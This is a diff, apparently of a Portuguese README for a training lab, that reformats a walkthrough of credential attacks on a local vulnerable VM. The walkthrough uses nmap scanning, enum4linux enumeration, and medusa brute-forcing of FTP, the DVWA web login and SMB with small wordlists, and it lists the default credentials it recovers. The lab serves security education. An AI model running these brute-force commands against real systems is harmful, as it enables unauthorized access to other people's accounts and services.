@@ -22,71 +22,71 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
 
 ### Alcançando o IP
 
-ping -c 3 192.168.56.101
+    ping -c 3 192.168.56.101
 
 ### Checando as portas disponiveis
 
-nmap -sV -p 21,21,80,445,139 192.168.56.101
+    nmap -sV -p 21,21,80,445,139 192.168.56.101
 
-    -sV checa a versão dos serviços
-    -p checa as portas
+   -sV checa a versão dos serviços 
+   -p checa as portas
 
 
 ### Criando arquivos de usuários e senhas comuns
 
-echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
-echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+    echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+    echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 
 ### Testando conexão com serviço aberto
 
-ftp 192.168.56.101
+    ftp 192.168.56.101
 
-    sem saber usuário e senha não é possível acessar
+   sem saber usuário e senha não é possível acessar
 
 
 ### Ataque de força bruta via FTP
 
-medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
+    medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 
-    -U - arquivo com a lista de usuários a testar
-    -P - arquivo com a lista de senhas a testar
-    -M ftp - define o serviço alvo como FTP
-    -t 6 - número de tentativas simultâneas (threads)
+   -U - arquivo com a lista de usuários a testar
+   -P - arquivo com a lista de senhas a testar
+   -M ftp - define o serviço alvo como FTP
+   -t 6 - número de tentativas simultâneas (threads)
 
 
 ### Testando conexão novamente
 
-ftp 192.168.56.101
+    ftp 192.168.56.101
 
-user: msfadmin
-pass: msfadmin
+   user: msfadmin
+   pass: msfadmin
 
-login realizado com sucesso
+   login realizado com sucesso
 
 ----------------------------------------------------------------------------------------------------------------------
 ### através do navegador Firefox
 
-192.168.56.101/dvwa/login.php
+    192.168.56.101/dvwa/login.php
 
-na aba desenvolvedor checamos os parâmetros
-username
-password
-Login
+   na aba desenvolvedor checamos os parâmetros:
+   username
+   password
+   Login
 
-### Invadindo o site com medusa
+### Invadindo web com medusa
 
-medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
--m PAGE:'/dvwa/login.php' \
--m FORM:'username=^USER^&password=^PASS^&Login=Login' \
--m 'FAIL=Login failed' -t 6
+    medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
+    -m PAGE:'/dvwa/login.php' \
+    -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+    -m 'FAIL=Login failed' -t 6
 
 
-### Acesso ao site
+### Acesso web
 
-username: admin
-password: password
+   username: admin
+   password: password
 
-login realizado com sucesso
+   login realizado com sucesso
 
 --------------------------------------------------------------------------------------------------------------------
 ## Validação de acesso via SMB
@@ -94,39 +94,39 @@ login realizado com sucesso
 
 ### Enumeração de usuários com Enum4linux
 
-enum4linux -a 192.168.56.101 | tee enum4_output.txt
+    enum4linux -a 192.168.56.101 | tee enum4_output.txt
 
-    -a - ativa todas as técnicas de enumeração disponíveis
-    tee - exibe a saída na tela e, ao mesmo tempo, salva em um arquivo (enum4_output.txt)
+   -a - ativa todas as técnicas de enumeração disponíveis
+   tee - exibe a saída na tela e, ao mesmo tempo, salva em um arquivo (enum4_output.txt)
 
-less enum4_output.txt
+    less enum4_output.txt
 
-lerá o que o comando imprimiu dentro do arquivo
+   lerá o que o comando imprimiu dentro do arquivo
 
 
 ### Criando wordlists
 
-echo -e "user\nmsfadmin\nservice" > smb_users.txt
-echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+    echo -e "user\nmsfadmin\nservice" > smb_users.txt
+    echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
 
 
 ### Aplicando a medusa
 
-medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+    medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
 
-    -M para indicar o ataque no smbnt
-    -T 50 para até 50 hosts paralelos
+   -M para indicar o ataque no smbnt
+   -T 50 para até 50 hosts paralelos
 
-Access Found
-  User: msfadmin
-  Password: msfadmin
+   Access Found
+     User: msfadmin
+     Password: msfadmin
   
   
 ### Conectando no acesso encontrado
 
-smbclient -L //192.168.56.101 -U msfadmin
+    smbclient -L //192.168.56.101 -U msfadmin
 
-    Password for [WORKGROUP\msfadmin]: msfadmin
+   Password for [WORKGROUP\msfadmin]: msfadmin
 
   Login realizado com sucesso
 
